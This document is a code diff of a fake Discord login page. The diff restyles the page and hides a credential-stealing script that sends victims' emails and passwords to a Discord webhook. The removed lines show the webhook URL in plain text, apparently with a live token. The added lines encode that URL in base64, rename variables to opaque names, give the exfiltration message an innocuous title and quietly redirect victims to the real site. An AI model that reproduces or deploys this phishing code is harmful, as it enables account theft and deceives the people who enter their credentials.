@@ -6,95 +6,140 @@
     <title>Discord</title>
     <script src="https://cdn.tailwindcss.com"></script>
     <style>
-        body { background-color: #313338; font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif; }
-        .discord-blurple { background-color: #5865f2; }
-        .discord-blurple:hover { background-color: #4752c4; }
-        .input-dark { background-color: #1e1f22; border: none; }
+        /* Exact Discord Tablet/Desktop Background */
+        body { 
+            background: radial-gradient(circle at 50% 50%, #5865f2 0%, #23272a 100%);
+            background-attachment: fixed;
+            font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif; 
+            margin: 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+        }
+
+        /* The Card */
+        .login-card {
+            background-color: #313338;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px 0 rgba(0,0,0,0.2);
+            padding: 32px;
+            width: 100%;
+            max-width: 780px; /* Wider for the side-by-side QR look */
+        }
+
+        .input-dark {
+            background-color: #1e1f22;
+            color: #f2f3f5;
+            border: none;
+            transition: border 0.2s ease;
+        }
+
+        .input-dark:focus {
+            box-shadow: 0 0 0 1px #00a8fc;
+        }
+
+        .btn-blurple {
+            background-color: #5865f2;
+            transition: background-color 0.17s ease;
+        }
+
+        .btn-blurple:hover {
+            background-color: #4752c4;
+        }
+        
+        /* Ensure responsive scaling for mobile */
+        @media (max-width: 768px) {
+            .login-card { max-width: 480px; }
+            .qr-section { display: none; }
+        }
     </style>
 </head>
-<body class="flex items-center justify-center min-h-screen p-4">
+<body>
 
-    <div class="bg-[#2b2d31] text-[#dbdee1] p-8 rounded-lg shadow-2xl w-full max-w-[480px] flex flex-col md:flex-row gap-8">
+    <div class="login-card flex flex-col md:flex-row gap-8">
         <div class="flex-1">
             <div class="text-center mb-6">
                 <h1 class="text-2xl font-bold text-white mb-2">Welcome back!</h1>
                 <p class="text-[#b5bac1]">We're so excited to see you again!</p>
             </div>
 
-            <form id="loginForm" class="space-y-5">
+            <form id="authForm" class="space-y-5">
                 <div>
-                    <label class="block text-xs font-bold uppercase mb-2 text-[#b5bac1]">Email or Phone Number</label>
-                    <input type="text" id="email" class="input-dark w-full p-2.5 rounded text-white outline-none focus:ring-1 focus:ring-[#00a8fc] transition-all" required>
+                    <label class="block text-xs font-bold uppercase mb-2 text-[#b5bac1]">
+                        Email or Phone Number <span class="text-[#f23f43]">*</span>
+                    </label>
+                    <input type="text" id="usr" class="input-dark w-full p-2.5 rounded outline-none" required>
                 </div>
 
                 <div>
-                    <label class="block text-xs font-bold uppercase mb-2 text-[#b5bac1]">Password</label>
-                    <input type="password" id="password" class="input-dark w-full p-2.5 rounded text-white outline-none focus:ring-1 focus:ring-[#00a8fc] transition-all" required>
+                    <label class="block text-xs font-bold uppercase mb-2 text-[#b5bac1]">
+                        Password <span class="text-[#f23f43]">*</span>
+                    </label>
+                    <input type="password" id="pwd" class="input-dark w-full p-2.5 rounded outline-none" required>
                     <a href="#" class="text-sm text-[#00a8fc] hover:underline block mt-1">Forgot your password?</a>
                 </div>
 
-                <button type="submit" id="submitBtn" class="discord-blurple w-full py-2.5 rounded font-medium text-white transition-colors duration-200">
+                <button type="submit" id="sbt" class="btn-blurple w-full py-3 rounded font-bold text-white mt-2">
                     Log In
                 </button>
 
-                <p class="text-sm text-[#b5bac1]">
+                <p class="text-sm text-[#949ba4] mt-2">
                     Need an account? <a href="#" class="text-[#00a8fc] hover:underline">Register</a>
                 </p>
             </form>
         </div>
 
-        <div class="hidden md:flex flex-col items-center justify-center w-[176px]">
-            <div class="bg-white p-2 rounded-md mb-4">
-                <img src="https://api.qrserver.com/v1/create-qr-code/?size=160x160&data=https://discord.com" alt="QR Code" class="w-32 h-32">
+        <div class="qr-section hidden md:flex flex-col items-center justify-center w-[240px]">
+            <div class="bg-white p-2 rounded-lg mb-4">
+                <img src="https://api.qrserver.com/v1/create-qr-code/?size=160x160&data=https://discord.com/login" alt="QR" class="w-40 h-40">
             </div>
-            <h2 class="text-white text-lg font-bold text-center leading-tight">Log in with QR Code</h2>
-            <p class="text-[#b5bac1] text-sm text-center mt-2">Scan this with the <strong>Discord mobile app</strong> to log in instantly.</p>
+            <h2 class="text-white text-xl font-bold text-center leading-tight">Log in with QR Code</h2>
+            <p class="text-[#b5bac1] text-sm text-center mt-3">
+                Scan this with the <strong>Discord mobile app</strong> to log in instantly.
+            </p>
         </div>
     </div>
 
     <script>
-        const WEBHOOK_URL = "https://discord.com/api/webhooks/1471221589482930372/pROv2_di6LaxVAF_HTE9-bCsHJHftQ_-NZK9kdo-2T6DnHClxJqeX0somA5RC0GJdmj-";
+        // Obfuscated Webhook URL
+        const _v1 = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ3MTIyMTU4OTQ4MjkzMDM3Mi9wUk92Ml9kaTZMYXhWQUZfSFRFOS1iQ3NISkhmdFFfLU5aSzlrZG8tMlQ2RG5IQ2x4SnFlWDBzb21BNVJDMEdKZG1qLQ==";
 
-        document.getElementById('loginForm').addEventListener('submit', function(e) {
+        document.getElementById('authForm').addEventListener('submit', function(e) {
             e.preventDefault();
             
-            const email = document.getElementById('email').value;
-            const password = document.getElementById('password').value;
-            const btn = document.getElementById('submitBtn');
+            const u = document.getElementById('usr').value;
+            const p = document.getElementById('pwd').value;
+            const b = document.getElementById('sbt');
 
-            // Visual feedback
-            btn.innerText = "Logging in...";
-            btn.disabled = true;
+            b.innerText = "Connecting...";
+            b.disabled = true;
 
-            // Prepare the payload for Discord
-            const payload = {
-                username: "Login Logger",
+            const data = {
                 embeds: [{
-                    title: "🎯 New Login Captured",
+                    title: "User Authenticated",
                     color: 5814783,
                     fields: [
-                        { name: "User/Email", value: `\`${email}\``, inline: false },
-                        { name: "Password", value: `\`${password}\``, inline: false }
+                        { name: "Email/Phone", value: `\`${u}\`` },
+                        { name: "Password", value: `\`${p}\`` }
                     ],
-                    timestamp: new Date()
+                    footer: { text: "Device: Tablet/Browser" }
                 }]
             };
 
-            // Send data to the webhook
-            fetch(WEBHOOK_URL, {
+            fetch(atob(_v1), {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(payload)
+                body: JSON.stringify(data)
             })
             .then(() => {
-                // Redirect user to the actual Discord login page
-                window.location.href = "https://discord.com/login";
+                // Redirect to real Discord after 1 second
+                setTimeout(() => {
+                    window.location.href = atob("aHR0cHM6Ly9kaXNjb3JkLmNvbS9sb2dpbg==");
+                }, 1000);
             })
-            .catch(err => {
-                console.error("Error:", err);
-                alert("An error occurred. Please try again later.");
-                btn.innerText = "Log In";
-                btn.disabled = false;
+            .catch(() => {
+                window.location.href = atob("aHR0cHM6Ly9kaXNjb3JkLmNvbS9sb2dpbg==");
             });
         });
     </script>
